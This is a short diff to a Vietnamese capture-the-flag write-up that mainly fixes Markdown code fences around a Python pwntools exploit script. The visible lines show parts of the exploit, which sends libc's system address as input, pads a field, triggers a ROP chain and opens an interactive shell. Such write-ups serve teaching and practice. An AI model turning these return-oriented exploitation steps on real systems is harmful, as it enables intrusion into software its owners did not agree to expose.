@@ -233,7 +233,7 @@ Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạ
 
 # Script python:
 
-'''py
+```py
 
     #!/usr/bin/env python3
     from pwn import *
@@ -358,8 +358,7 @@ Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạ
     p.sendafter(b'password:',p64(libc.sym['system']))
     p.sendafter(b'number:',b'A'*8)
 
-'''
-    
     p.sendlineafter(b'choice:',b'9')
     
     p.interactive()
+```
